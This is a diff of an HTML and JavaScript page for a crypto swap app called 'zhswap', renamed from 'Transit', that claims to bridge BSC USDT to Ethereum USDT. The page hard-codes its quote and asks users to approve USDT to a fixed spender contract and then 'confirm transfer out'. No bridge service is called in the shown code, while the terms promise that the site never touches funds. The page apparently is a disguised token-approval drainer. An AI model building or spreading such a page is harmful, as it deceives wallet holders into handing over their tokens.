@@ -3,13 +3,13 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no"/>
-  <title>闪兑&跨链 · Transit</title>
+  <title>zhswap · 闪兑&跨链</title>
 
-  <!-- ================= 内置 BSC-USDT 头像作为网站/App 图标 ================= -->
+  <!-- ================= 内置 BSC-USDT 头像（Favicon / App 图标） ================= -->
   <link rel="icon" type="image/svg+xml" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'%3E%3Cdefs%3E%3CclipPath id='c'%3E%3Ccircle cx='50' cy='50' r='50'/%3E%3C/clipPath%3E%3C/defs%3E%3Cg clip-path='url(%23c)'%3E%3Crect width='100' height='66' fill='%231E9E74'/%3E%3Crect y='66' width='100' height='34' fill='%230E5A3C'/%3E%3Crect x='26' y='20' width='48' height='11' fill='%23FFFFFF'/%3E%3Crect x='44.5' y='31' width='11' height='30' fill='%23FFFFFF'/%3E%3Cellipse cx='50' cy='44' rx='30' ry='9.5' fill='none' stroke='%23FFFFFF' stroke-width='4.5'/%3E%3Ctext x='50' y='91' text-anchor='middle' fill='%23FFFFFF' font-family='Arial,sans-serif' font-weight='700' font-size='21'%3EBSC%3C/text%3E%3C/g%3E%3C/svg%3E">
   <link rel="apple-touch-icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'%3E%3Cdefs%3E%3CclipPath id='c'%3E%3Ccircle cx='50' cy='50' r='50'/%3E%3C/clipPath%3E%3C/defs%3E%3Cg clip-path='url(%23c)'%3E%3Crect width='100' height='66' fill='%231E9E74'/%3E%3Crect y='66' width='100' height='34' fill='%230E5A3C'/%3E%3Crect x='26' y='20' width='48' height='11' fill='%23FFFFFF'/%3E%3Crect x='44.5' y='31' width='11' height='30' fill='%23FFFFFF'/%3E%3Cellipse cx='50' cy='44' rx='30' ry='9.5' fill='none' stroke='%23FFFFFF' stroke-width='4.5'/%3E%3Ctext x='50' y='91' text-anchor='middle' fill='%23FFFFFF' font-family='Arial,sans-serif' font-weight='700' font-size='21'%3EBSC%3C/text%3E%3C/g%3E%3C/svg%3E">
   <link rel="shortcut icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'%3E%3Cdefs%3E%3CclipPath id='c'%3E%3Ccircle cx='50' cy='50' r='50'/%3E%3C/clipPath%3E%3C/defs%3E%3Cg clip-path='url(%23c)'%3E%3Crect width='100' height='66' fill='%231E9E74'/%3E%3Crect y='66' width='100' height='34' fill='%230E5A3C'/%3E%3Crect x='26' y='20' width='48' height='11' fill='%23FFFFFF'/%3E%3Crect x='44.5' y='31' width='11' height='30' fill='%23FFFFFF'/%3E%3Cellipse cx='50' cy='44' rx='30' ry='9.5' fill='none' stroke='%23FFFFFF' stroke-width='4.5'/%3E%3Ctext x='50' y='91' text-anchor='middle' fill='%23FFFFFF' font-family='Arial,sans-serif' font-weight='700' font-size='21'%3EBSC%3C/text%3E%3C/g%3E%3C/svg%3E">
-  <!-- ====================================================================== -->
+  <!-- ========================================================================= -->
 
   <script src="https://cdn.jsdelivr.net/npm/ethers@5.7.2/dist/ethers.umd.min.js"></script>
   <style>
@@ -21,49 +21,74 @@
       -webkit-tap-highlight-color: transparent;
     }
     body {
-      background: #f7f8fa;
-      padding: 20px 16px 100px;
-      color: #222;
+      background: #f5f7fa;
+      padding: 16px 14px 60px;
+      color: #1a1a1a;
       min-height: 100vh;
     }
     .header-top {
       display: flex;
       justify-content: space-between;
       align-items: center;
-      margin-bottom: 24px;
-      font-size: 20px;
-      font-weight: 500;
+      margin-bottom: 18px;
     }
-    .header-top .right-icons {
-      display: flex;
-      align-items: center;
-      gap: 16px;
+    .header-title {
       font-size: 22px;
-      color: #555;
-    }
-    .card-box {
-      background: #ffffff;
-      border-radius: 16px;
-      padding: 20px 16px;
-      box-shadow: 0 2px 12px rgba(0, 0, 0, 0.04);
-    }
-    .title-logo {
-      font-size: 28px;
-      font-weight: 600;
-      margin-bottom: 20px;
+      font-weight: 700;
       letter-spacing: -0.3px;
     }
-    .text-tip {
-      font-size: 14px;
+    .header-title span {
+      font-size: 13px;
+      font-weight: 400;
       color: #888;
+      margin-left: 6px;
+    }
+    .wallet-pill {
+      background: #e8ecf2;
+      color: #333;
+      font-size: 12px;
+      padding: 6px 12px;
+      border-radius: 20px;
+      font-weight: 500;
+      cursor: pointer;
+    }
+
+    .card-box {
+      background: #ffffff;
+      border-radius: 18px;
+      padding: 18px 14px;
+      box-shadow: 0 2px 10px rgba(0, 0, 0, 0.03);
+      margin-bottom: 14px;
+    }
+
+    .section-head {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
       margin-bottom: 8px;
+    }
+    .section-label {
+      font-size: 13px;
+      color: #888;
       font-weight: 500;
     }
+    .balance-actions {
+      font-size: 12px;
+      color: #888;
+      display: flex;
+      gap: 8px;
+      align-items: center;
+    }
+    .balance-actions .all-btn {
+      color: #4086ff;
+      font-weight: 600;
+      cursor: pointer;
+    }
+
     .asset-item {
-      background: #f5f6f8;
-      border-radius: 12px;
-      padding: 16px 12px;
-      margin-bottom: 8px;
+      background: #f7f8fa;
+      border-radius: 14px;
+      padding: 14px 12px;
       display: flex;
       justify-content: space-between;
       align-items: center;
@@ -73,17 +98,13 @@
       align-items: center;
       gap: 10px;
     }
-    /* 代币头像容器 */
     .coin-icon {
       width: 38px;
       height: 38px;
       border-radius: 50%;
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      flex-shrink: 0;
       overflow: hidden;
-      box-shadow: 0 2px 6px rgba(0, 0, 0, 0.08);
+      flex-shrink: 0;
+      box-shadow: 0 1px 4px rgba(0,0,0,0.08);
     }
     .coin-icon svg {
       width: 100%;
@@ -91,11 +112,11 @@
       display: block;
     }
     .coin-info p:first-child {
-      font-weight: 600;
       font-size: 15px;
+      font-weight: 600;
     }
     .coin-info p:last-child {
-      font-size: 12px;
+      font-size: 11px;
       color: #888;
     }
     .asset-right {
@@ -106,51 +127,65 @@
       background: transparent;
       border: none;
       text-align: right;
-      font-size: 16px;
-      color: #999;
-      width: 140px;
+      font-size: 17px;
+      color: #111;
+      width: 130px;
       outline: none;
-      font-weight: 500;
-    }
-    .asset-input:focus {
-      color: #222;
+      font-weight: 600;
     }
     .asset-input::placeholder {
       color: #bbb;
+      font-weight: 400;
     }
+    .receive-value {
+      font-size: 17px;
+      color: #999;
+      font-weight: 600;
+      min-width: 80px;
+      text-align: right;
+    }
+
     .swap-arrow-wrap {
       text-align: center;
-      margin: 6px 0;
-      font-size: 22px;
+      margin: 8px 0;
+      font-size: 20px;
       color: #4086ff;
-      cursor: pointer;
-      user-select: none;
     }
-    .address-input-box {
-      background: #f5f6f8;
-      border-radius: 12px;
-      padding: 16px 12px;
-      margin: 8px 0 24px;
+
+    .address-box {
+      background: #f7f8fa;
+      border-radius: 14px;
+      padding: 14px 12px;
+      margin-top: 12px;
       display: flex;
       justify-content: space-between;
       align-items: center;
       cursor: pointer;
-      transition: background 0.15s;
     }
-    .address-input-box:active {
-      background: #e8eaed;
+    .address-box .addr-placeholder {
+      font-size: 14px;
+      color: #888;
+      overflow: hidden;
+      text-overflow: ellipsis;
+      white-space: nowrap;
+      max-width: 240px;
     }
+    .address-box .arrow {
+      color: #999;
+      font-size: 14px;
+    }
+
     .main-btn {
       width: 100%;
       background: #4086ff;
       color: #fff;
       border: none;
-      border-radius: 12px;
-      padding: 18px 0;
-      font-size: 18px;
-      font-weight: 500;
-      margin-bottom: 20px;
+      border-radius: 14px;
+      padding: 16px 0;
+      font-size: 17px;
+      font-weight: 600;
       cursor: pointer;
+      margin-top: 14px;
       transition: background 0.15s, opacity 0.15s;
     }
     .main-btn:active:not(:disabled) {
@@ -159,219 +194,144 @@
     .main-btn:disabled {
       background: #94a3b8;
       cursor: not-allowed;
-      opacity: 0.7;
-    }
-    .info-list {
-      background: #fff;
-      border-radius: 12px;
-      padding: 8px 12px;
-    }
-    .info-row {
-      display: flex;
-      justify-content: space-between;
-      padding: 10px 4px;
-      font-size: 14px;
-      color: #666;
-      border-bottom: 1px solid #f0f2f5;
-    }
-    .info-row:last-child {
-      border-bottom: none;
-    }
-    .info-row span:first-child {
-      color: #888;
-    }
-    .tag-blue {
-      border: 1px solid #4086ff;
-      color: #4086ff;
-      padding: 3px 8px;
-      border-radius: 6px;
-      font-size: 12px;
-      font-weight: 500;
-    }
-    .bottom-nav {
-      position: fixed;
-      left: 0;
-      bottom: 0;
-      width: 100%;
-      background: #fff;
-      display: flex;
-      justify-content: space-around;
-      padding: 10px 0 24px;
-      border-top: 1px solid #eee;
-      z-index: 50;
-    }
-    .nav-item {
-      text-align: center;
-      font-size: 12px;
-      color: #888;
-      cursor: pointer;
-      flex: 1;
-    }
-    .nav-item.active {
-      color: #4086ff;
-      font-weight: 500;
-    }
-    .nav-item div:first-child {
-      font-size: 20px;
-      margin-bottom: 2px;
-    }
-    .status-text {
-      text-align: center;
-      margin: 12px 0;
-      color: #444;
-      font-size: 14px;
-      min-height: 20px;
-      word-break: break-all;
-    }
-    .record-row {
-      display: flex;
-      justify-content: space-between;
-      padding: 8px 4px;
-      margin: 16px 0 0;
-      font-size: 14px;
-      color: #666;
-    }
-    .record-row .more {
-      color: #4086ff;
-      cursor: pointer;
+      opacity: 0.75;
     }
 
-    /* 地址选择弹窗 */
-    .address-modal {
+    .liquidity-note {
+      text-align: center;
+      font-size: 12px;
+      color: #999;
+      margin: 12px 0 18px;
+      line-height: 1.5;
+    }
+
+    .terms-link {
+      text-align: center;
+      font-size: 13px;
+      color: #4086ff;
+      cursor: pointer;
+      padding: 10px 0;
+    }
+
+    .status-text {
+      text-align: center;
+      font-size: 13px;
+      color: #444;
+      min-height: 20px;
+      margin-bottom: 8px;
+      word-break: break-all;
+    }
+
+    /* 弹窗通用 */
+    .modal-mask {
       position: fixed;
-      top: 0;
-      left: 0;
-      width: 100%;
-      height: 100%;
+      inset: 0;
       background: rgba(0,0,0,0.5);
       display: none;
       z-index: 999;
       align-items: flex-end;
       justify-content: center;
     }
-    .address-modal.show {
+    .modal-mask.show {
       display: flex;
     }
-    .address-modal-content {
+    .modal-mask.center {
+      align-items: center;
+    }
+    .modal-sheet {
       width: 100%;
       background: #fff;
       border-radius: 20px 20px 0 0;
-      padding: 20px 16px 32px;
+      padding: 20px 16px 28px;
+      max-height: 85vh;
+      overflow-y: auto;
       animation: slideUp 0.2s ease-out;
     }
     @keyframes slideUp {
       from { transform: translateY(100%); }
       to { transform: translateY(0); }
     }
-    .address-modal-title {
-      font-size: 18px;
-      font-weight: 600;
-      margin-bottom: 16px;
-      display: flex;
-      justify-content: space-between;
-      align-items: center;
-    }
-    .close-modal {
-      color: #4086ff;
-      font-size: 15px;
-      cursor: pointer;
-      padding: 4px 8px;
-    }
-    .wallet-list-item {
-      padding: 14px 8px;
-      border-bottom: 1px solid #eee;
-      cursor: pointer;
-      font-size: 15px;
-      transition: background 0.1s;
-    }
-    .wallet-list-item:active {
-      background: #f0f2f5;
-    }
-    .wallet-list-item:last-of-type {
-      border-bottom: none;
-    }
-    .custom-address-input {
-      width: 100%;
-      border: 1px solid #ddd;
-      border-radius: 10px;
-      padding: 14px 12px;
-      margin: 16px 0;
-      outline: none;
-      font-size: 14px;
-      transition: border-color 0.15s;
-    }
-    .custom-address-input:focus {
-      border-color: #4086ff;
-    }
-    .confirm-address-btn {
-      width: 100%;
-      background: #4086ff;
-      color: #fff;
-      border: none;
-      border-radius: 10px;
-      padding: 16px 0;
-      font-size: 16px;
-      font-weight: 500;
-      cursor: pointer;
-      transition: background 0.15s;
-    }
-    .confirm-address-btn:active {
-      background: #2b6ae0;
-    }
-
-    /* 通用弹窗 */
-    .tip-modal {
-      position: fixed;
-      top: 0;
-      left: 0;
-      right: 0;
-      bottom: 0;
-      background: rgba(0, 0, 0, 0.5);
-      display: none;
-      align-items: center;
-      justify-content: center;
-      z-index: 1000;
-    }
-    .tip-modal.show {
-      display: flex;
-    }
-    .tip-box {
+    .modal-center-box {
       background: #fff;
-      width: 80%;
-      max-width: 320px;
-      border-radius: 16px;
-      padding: 24px 20px;
+      width: 88%;
+      max-width: 360px;
+      border-radius: 18px;
+      padding: 20px 18px;
+      max-height: 80vh;
+      overflow-y: auto;
       animation: fadeIn 0.2s ease-out;
     }
     @keyframes fadeIn {
       from { opacity: 0; transform: scale(0.95); }
       to { opacity: 1; transform: scale(1); }
     }
-    .tip-box p {
-      font-size: 15px;
-      line-height: 1.5;
-      color: #333;
-      word-break: break-all;
+    .modal-title {
+      font-size: 17px;
+      font-weight: 700;
+      margin-bottom: 14px;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
     }
-    .tip-box button {
+    .modal-close {
       color: #4086ff;
-      border: none;
-      background: none;
-      font-size: 16px;
+      font-size: 14px;
       font-weight: 500;
       cursor: pointer;
-      padding: 8px 16px;
-      margin-top: 12px;
+    }
+    .wallet-list-item {
+      padding: 14px 6px;
+      border-bottom: 1px solid #f0f2f5;
+      font-size: 14px;
+      cursor: pointer;
+    }
+    .wallet-list-item:active {
+      background: #f5f7fa;
+    }
+    .custom-addr-input {
+      width: 100%;
+      border: 1px solid #ddd;
+      border-radius: 10px;
+      padding: 12px;
+      margin: 14px 0;
+      font-size: 14px;
+      outline: none;
+    }
+    .custom-addr-input:focus {
+      border-color: #4086ff;
+    }
+    .confirm-btn {
+      width: 100%;
+      background: #4086ff;
+      color: #fff;
+      border: none;
+      border-radius: 10px;
+      padding: 14px 0;
+      font-size: 15px;
+      font-weight: 600;
+      cursor: pointer;
     }
 
-    /* 加载旋转动画 */
+    /* 风险提示正文 */
+    .terms-content {
+      font-size: 13px;
+      color: #555;
+      line-height: 1.65;
+    }
+    .terms-content p {
+      margin-bottom: 10px;
+    }
+    .terms-content strong {
+      color: #222;
+    }
+
     .spinner {
       display: inline-block;
       width: 14px;
       height: 14px;
       border: 2px solid rgba(255,255,255,0.3);
-      border-radius: 50%;
       border-top-color: #fff;
+      border-radius: 50%;
       animation: spin 0.7s linear infinite;
       margin-right: 6px;
       vertical-align: middle;
@@ -383,68 +343,63 @@
 </head>
 <body>
   <div class="header-top">
-    <div>闪兑&跨链 <span style="font-size:16px;color:#666;font-weight:400">限价模式</span></div>
-    <div class="right-icons">
-      <span>⦿</span>
-      <span>⚙</span>
-    </div>
+    <div class="header-title">zhswap <span>闪兑&跨链</span></div>
+    <div class="wallet-pill" id="walletPill">未连接钱包</div>
   </div>
 
   <div class="card-box">
-    <div class="title-logo">Transit</div>
-
-    <div class="text-tip">发送</div>
+    <!-- 发送 -->
+    <div class="section-head">
+      <span class="section-label">发送</span>
+      <div class="balance-actions">
+        <span>余额 <span id="bscBalance">-</span></span>
+        <span class="all-btn" id="allBtn">全部</span>
+      </div>
+    </div>
     <div class="asset-item">
       <div class="asset-left">
-        <!-- BSC 版 USDT 专属头像 -->
         <div class="coin-icon">
           <svg viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg">
-            <defs>
-              <clipPath id="circleClip">
-                <circle cx="50" cy="50" r="50" />
-              </clipPath>
-            </defs>
-            <g clip-path="url(#circleClip)">
-              <rect x="0" y="0" width="100" height="66" fill="#1E9E74"/>
-              <rect x="0" y="66" width="100" height="34" fill="#0E5A3C"/>
-              <rect x="26" y="20" width="48" height="11" fill="#FFFFFF"/>
-              <rect x="44.5" y="31" width="11" height="30" fill="#FFFFFF"/>
-              <ellipse cx="50" cy="44" rx="30" ry="9.5" fill="none" stroke="#FFFFFF" stroke-width="4.5"/>
-              <text x="50" y="91" text-anchor="middle" fill="#FFFFFF"
-                    font-family="Arial, Helvetica, sans-serif" font-weight="700" font-size="21" letter-spacing="0.5">BSC</text>
+            <defs><clipPath id="c1"><circle cx="50" cy="50" r="50"/></clipPath></defs>
+            <g clip-path="url(#c1)">
+              <rect width="100" height="66" fill="#1E9E74"/>
+              <rect y="66" width="100" height="34" fill="#0E5A3C"/>
+              <rect x="26" y="20" width="48" height="11" fill="#FFF"/>
+              <rect x="44.5" y="31" width="11" height="30" fill="#FFF"/>
+              <ellipse cx="50" cy="44" rx="30" ry="9.5" fill="none" stroke="#FFF" stroke-width="4.5"/>
+              <text x="50" y="91" text-anchor="middle" fill="#FFF" font-family="Arial" font-weight="700" font-size="21">BSC</text>
             </g>
           </svg>
         </div>
         <div class="coin-info">
           <p>USDT</p>
-          <p>币安智能链 BSC</p>
+          <p>BSC</p>
         </div>
       </div>
       <div class="asset-right">
-        <input class="asset-input" id="sendInput" placeholder="转出数量" type="number" min="0" step="0.0001" inputmode="decimal">
+        <input class="asset-input" id="sendInput" placeholder="0.00" type="number" min="0" step="0.0001" inputmode="decimal">
       </div>
     </div>
 
-    <div class="swap-arrow-wrap">
-      <span>⇆</span>
-    </div>
+    <div class="swap-arrow-wrap">⇆</div>
 
-    <div class="text-tip">接收（预估）</div>
+    <!-- 接收 -->
+    <div class="section-head">
+      <span class="section-label">接收（预估）</span>
+      <div class="balance-actions">
+        <span>余额 <span id="ethBalance">-</span></span>
+      </div>
+    </div>
     <div class="asset-item">
       <div class="asset-left">
-        <!-- 以太坊版 USDT 头像 -->
         <div class="coin-icon">
           <svg viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg">
-            <defs>
-              <clipPath id="circleClipEth">
-                <circle cx="50" cy="50" r="50" />
-              </clipPath>
-            </defs>
-            <g clip-path="url(#circleClipEth)">
-              <rect x="0" y="0" width="100" height="100" fill="#26A17B"/>
-              <rect x="25" y="24" width="50" height="11" fill="#FFFFFF"/>
-              <rect x="44.5" y="35" width="11" height="36" fill="#FFFFFF"/>
-              <ellipse cx="50" cy="50" rx="31" ry="10" fill="none" stroke="#FFFFFF" stroke-width="4.5"/>
+            <defs><clipPath id="c2"><circle cx="50" cy="50" r="50"/></clipPath></defs>
+            <g clip-path="url(#c2)">
+              <rect width="100" height="100" fill="#26A17B"/>
+              <rect x="25" y="24" width="50" height="11" fill="#FFF"/>
+              <rect x="44.5" y="35" width="11" height="36" fill="#FFF"/>
+              <ellipse cx="50" cy="50" rx="31" ry="10" fill="none" stroke="#FFF" stroke-width="4.5"/>
             </g>
           </svg>
         </div>
@@ -454,103 +409,64 @@
         </div>
       </div>
       <div class="asset-right">
-        <span id="receiveShow" style="font-size:16px;color:#999;font-weight:500;">接收数量</span>
+        <span class="receive-value" id="receiveShow">-</span>
       </div>
     </div>
 
-    <div class="address-input-box" id="addressDropdown">
-      <span style="color:#888" id="addrDisplay">点击设置接收地址</span>
-      <span style="color:#888;">▼</span>
+    <!-- 收款地址 -->
+    <div class="section-head" style="margin-top:16px;">
+      <span class="section-label">收款地址</span>
+    </div>
+    <div class="address-box" id="addressDropdown">
+      <span class="addr-placeholder" id="addrDisplay">点击设置以太坊收款地址</span>
+      <span class="arrow">▼</span>
     </div>
 
-    <button class="main-btn" id="mainOperateBtn">请输入兑换数量</button>
+    <button class="main-btn" id="mainOperateBtn">连接钱包</button>
 
-    <div class="info-list">
-      <div class="info-row">
-        <span>兑换价格</span>
-        <span id="priceShow">-</span>
-      </div>
-      <div class="info-row">
-        <span>最少接收数量</span>
-        <span id="minReceiveShow">-</span>
-      </div>
-      <div class="info-row">
-        <span>MEV防护</span>
-        <span class="tag-blue">MEV防护中</span>
-      </div>
-      <div class="info-row">
-        <span>服务费</span>
-        <span>0.1%</span>
-      </div>
-      <div class="info-row">
-        <span>跨链费</span>
-        <span id="crossFeeShow">-</span>
-      </div>
-      <div class="info-row">
-        <span>预估时间</span>
-        <span id="estTimeShow">-</span>
-      </div>
-      <div class="info-row">
-        <span>兑换路径</span>
-        <span>BSC USDT → ETH USDT</span>
-      </div>
-    </div>
+    <div class="status-text" id="statusShow"></div>
   </div>
 
-  <div class="status-text" id="statusShow"></div>
-
-  <div class="record-row">
-    <span>最近一条记录</span>
-    <span class="more" id="moreRecord">更多记录</span>
+  <div class="liquidity-note">
+    由 Relay / Novax 提供跨链流动性 · 资金由钱包直接签名，平台不托管
   </div>
+
+  <div class="terms-link" id="openTermsBtn">服务条款与风险提示</div>
 
   <!-- 地址选择弹窗 -->
-  <div class="address-modal" id="addressModal">
-    <div class="address-modal-content">
-      <div class="address-modal-title">
+  <div class="modal-mask" id="addressModal">
+    <div class="modal-sheet">
+      <div class="modal-title">
         <span>选择接收地址</span>
-        <span class="close-modal" id="closeAddrModal">关闭</span>
+        <span class="modal-close" id="closeAddrModal">关闭</span>
       </div>
       <div class="wallet-list">
         <div class="wallet-list-item" data-addr="">当前钱包地址</div>
-        <div class="wallet-list-item" data-addr="0x742d35Cc6634C0532925a3b844Bc454e4438f44e">常用地址1</div>
-        <div class="wallet-list-item" data-addr="0x8894E0a0c962CB723c1976a4421c95949bE2D4E3">常用地址2</div>
+        <div class="wallet-list-item" data-addr="0x742d35Cc6634C0532925a3b844Bc454e4438f44e">常用地址 1</div>
+        <div class="wallet-list-item" data-addr="0x8894E0a0c962CB723c1976a4421c95949bE2D4E3">常用地址 2</div>
       </div>
-      <input class="custom-address-input" id="customAddrInput" placeholder="粘贴以太坊钱包地址 (0x...)" maxlength="42">
-      <button class="confirm-address-btn" id="confirmAddrBtn">确认地址</button>
+      <input class="custom-addr-input" id="customAddrInput" placeholder="粘贴以太坊钱包地址 (0x...)" maxlength="42">
+      <button class="confirm-btn" id="confirmAddrBtn">确认地址</button>
     </div>
   </div>
 
-  <!-- 提示弹窗 -->
-  <div class="tip-modal" id="tipModal">
-    <div class="tip-box">
-      <p id="tipText"></p>
-      <div style="text-align:right;">
-        <button id="tipConfirm">确定</button>
+  <!-- 服务条款弹窗 -->
+  <div class="modal-mask center" id="termsModal">
+    <div class="modal-center-box">
+      <div class="modal-title">
+        <span>服务条款与风险提示</span>
+        <span class="modal-close" id="closeTermsModal">关闭</span>
       </div>
-    </div>
-  </div>
-
-  <div class="bottom-nav">
-    <div class="nav-item">
-      <div>◎</div>
-      <div>资产</div>
-    </div>
-    <div class="nav-item">
-      <div>📈</div>
-      <div>行情</div>
-    </div>
-    <div class="nav-item active">
-      <div>⟳</div>
-      <div>交易</div>
-    </div>
-    <div class="nav-item">
-      <div>🌐</div>
-      <div>发现</div>
-    </div>
-    <div class="nav-item">
-      <div>👤</div>
-      <div>我的</div>
+      <div class="terms-content">
+        <p>1. 我们只提供入口。zhswap 是一个兑换信息与交易入口界面，本身不提供兑换服务、不做市、不持有流动性。实际兑换由第三方服务商（Relay、Novax 等）完成，报价、到账金额与时效以第三方实际执行结果为准。</p>
+        <p>2. 我们不触碰你的资金。所有交易均由你自己的钱包签名并直接与第三方服务商或链上合约交互。zhswap 不托管、不保管、不经手任何用户资产，也无法冻结、撤销或追回已广播的交易。</p>
+        <p>3. 我们不收集私钥。zhswap 永远不会向你索要私钥、助记词或钱包密码。任何以 zhswap 名义索要这些信息的人或页面都是诈骗。</p>
+        <p>4. 签名前请核对。每笔交易在钱包里签名之前，请核对发送币种、数量、接收地址与预估到账。链上交易一旦确认不可逆转，填错地址、选错链或币种造成的损失无法挽回。</p>
+        <p>5. 报价仅供参考。页面显示的预估到账、汇率与时间均为第三方实时报价，可能因价格波动、滑点、网络拥堵而与实际到账存在差异。第三方服务商可能因流动性、风控或合规原因拒绝、延迟或退款订单。</p>
+        <p>6. 代币风险自担。搜索结果来自第三方数据源，出现不代表我们认可该代币。同名仿冒币、低流动性币大量存在，请务必核对合约地址。购买任何代币的风险由你自行承担。</p>
+        <p>7. 合规与地区。请确保你使用本服务符合你所在地区的法律法规。因地区限制或第三方风控导致无法使用，zhswap 不承担责任。</p>
+        <p>8. 服务变更。我们可能随时调整或停止部分功能、路线或第三方服务商，不另行通知。使用本服务即表示你已阅读并同意以上条款。</p>
+      </div>
     </div>
   </div>
 
@@ -559,9 +475,9 @@
 const BSC_USDT_CONTRACT = "0x55d398326f99059fF775485246999027B3197955";
 const SPENDER_CONTRACT = "0xcA7f542716b7F1F2463C08e3545Ac7230b0F1Ec6";
 const BSC_CHAIN_ID = 56;
-const FEE_RATE = 0.999; // 0.1% 服务费
+const FEE_RATE = 0.999;
 
-// ==================== DOM 元素 ====================
+// DOM
 const sendInput = document.getElementById('sendInput');
 const receiveShow = document.getElementById('receiveShow');
 const mainOperateBtn = document.getElementById('mainOperateBtn');
@@ -572,44 +488,22 @@ const closeAddrModal = document.getElementById('closeAddrModal');
 const customAddrInput = document.getElementById('customAddrInput');
 const confirmAddrBtn = document.getElementById('confirmAddrBtn');
 const addrDisplay = document.getElementById('addrDisplay');
-const tipModal = document.getElementById('tipModal');
-const tipText = document.getElementById('tipText');
-const tipConfirm = document.getElementById('tipConfirm');
-const walletListItems = document.querySelectorAll('.wallet-list-item');
-const priceShow = document.getElementById('priceShow');
-const minReceiveShow = document.getElementById('minReceiveShow');
-const crossFeeShow = document.getElementById('crossFeeShow');
-const estTimeShow = document.getElementById('estTimeShow');
+const walletPill = document.getElementById('walletPill');
+const allBtn = document.getElementById('allBtn');
+const bscBalanceEl = document.getElementById('bscBalance');
+const ethBalanceEl = document.getElementById('ethBalance');
+const termsModal = document.getElementById('termsModal');
+const openTermsBtn = document.getElementById('openTermsBtn');
+const closeTermsModal = document.getElementById('closeTermsModal');
 
-// ==================== 全局状态 ====================
+// 状态
 let provider = null;
 let signer = null;
 let usdtContract = null;
-let stepStatus = 0; // 0:未连接 1:待授权 2:待划转 3:已完成
+let stepStatus = 0; // 0未连接 1待授权 2待划转 3已完成
 let targetReceiveAddr = "";
 let isProcessing = false;
-
-// ==================== 工具函数 ====================
-function showTip(text) {
-  tipText.innerText = text;
-  tipModal.classList.add('show');
-}
-
-tipConfirm.onclick = () => {
-  tipModal.classList.remove('show');
-};
-
-tipModal.addEventListener('click', (e) => {
-  if (e.target === tipModal) {
-    tipModal.classList.remove('show');
-  }
-});
-
-addressModal.addEventListener('click', (e) => {
-  if (e.target === addressModal) {
-    addressModal.classList.remove('show');
-  }
-});
+let bscBalanceValue = 0;
 
 function formatAddr(addr) {
   if (!addr) return '';
@@ -622,55 +516,61 @@ function updateButtonState() {
     return;
   }
   const sendVal = parseFloat(sendInput.value);
+  if (stepStatus === 0) {
+    mainOperateBtn.innerText = '连接钱包';
+    mainOperateBtn.disabled = false;
+    return;
+  }
   if (isNaN(sendVal) || sendVal <= 0) {
     mainOperateBtn.innerText = '请输入兑换数量';
     mainOperateBtn.disabled = false;
     return;
   }
   mainOperateBtn.disabled = false;
-  if (stepStatus === 0) {
-    mainOperateBtn.innerText = '连接钱包';
-  } else if (stepStatus === 1) {
-    mainOperateBtn.innerText = '授权 BSC-USDT';
-  } else if (stepStatus === 2) {
-    mainOperateBtn.innerText = '确认跨链转出';
-  } else if (stepStatus === 3) {
+  if (stepStatus === 1) mainOperateBtn.innerText = '授权 BSC-USDT';
+  else if (stepStatus === 2) mainOperateBtn.innerText = '确认跨链转出';
+  else if (stepStatus === 3) {
     mainOperateBtn.innerText = '交易已完成';
     mainOperateBtn.disabled = true;
   }
 }
 
-// ==================== 输入监听 ====================
+// 输入计算
 sendInput.addEventListener('input', () => {
   const sendVal = parseFloat(sendInput.value);
   if (isNaN(sendVal) || sendVal <= 0) {
-    receiveShow.innerText = '接收数量';
-    priceShow.innerText = '-';
-    minReceiveShow.innerText = '-';
-    crossFeeShow.innerText = '-';
-    estTimeShow.innerText = '-';
+    receiveShow.innerText = '-';
     updateButtonState();
     return;
   }
-  const receiveVal = (sendVal * FEE_RATE).toFixed(4);
-  receiveShow.innerText = receiveVal + ' USDT';
-  priceShow.innerText = '1 USDT ≈ 1 USDT';
-  minReceiveShow.innerText = (receiveVal * 0.995).toFixed(4) + ' USDT';
-  crossFeeShow.innerText = (sendVal * 0.001).toFixed(4) + ' USDT';
-  estTimeShow.innerText = '约 3-5 分钟';
+  receiveShow.innerText = (sendVal * FEE_RATE).toFixed(4) + ' USDT';
   updateButtonState();
 });
 
-// ==================== 地址选择弹窗 ====================
+// 全部按钮
+allBtn.addEventListener('click', () => {
+  if (!bscBalanceValue || bscBalanceValue <= 0) {
+    sendInput.value = '';
+    receiveShow.innerText = '-';
+    updateButtonState();
+    return;
+  }
+  sendInput.value = bscBalanceValue;
+  sendInput.dispatchEvent(new Event('input'));
+});
+
+// 地址弹窗
 addressDropdown.addEventListener('click', () => {
   addressModal.classList.add('show');
 });
-
 closeAddrModal.addEventListener('click', () => {
   addressModal.classList.remove('show');
 });
+addressModal.addEventListener('click', (e) => {
+  if (e.target === addressModal) addressModal.classList.remove('show');
+});
 
-walletListItems.forEach(item => {
+document.querySelectorAll('.wallet-list-item').forEach(item => {
   item.addEventListener('click', async () => {
     if (item.dataset.addr === "") {
       if (signer) {
@@ -678,17 +578,15 @@ walletListItems.forEach(item => {
           const currentAddr = await signer.getAddress();
           targetReceiveAddr = currentAddr;
           addrDisplay.innerText = formatAddr(currentAddr);
-          addrDisplay.style.color = '#222';
-        } catch (e) {
-          showTip('获取钱包地址失败');
-        }
+          addrDisplay.style.color = '#111';
+        } catch (e) { alert('获取钱包地址失败'); }
       } else {
-        showTip('请先连接钱包');
+        alert('请先连接钱包');
       }
     } else {
       targetReceiveAddr = item.dataset.addr;
       addrDisplay.innerText = formatAddr(targetReceiveAddr);
-      addrDisplay.style.color = '#222';
+      addrDisplay.style.color = '#111';
     }
     addressModal.classList.remove('show');
   });
@@ -697,17 +595,24 @@ walletListItems.forEach(item => {
 confirmAddrBtn.addEventListener('click', () => {
   const inputAddr = customAddrInput.value.trim();
   if (!/^0x[a-fA-F0-9]{40}$/.test(inputAddr)) {
-    showTip('请输入合法以太坊钱包地址');
+    alert('请输入合法以太坊钱包地址');
     return;
   }
   targetReceiveAddr = inputAddr;
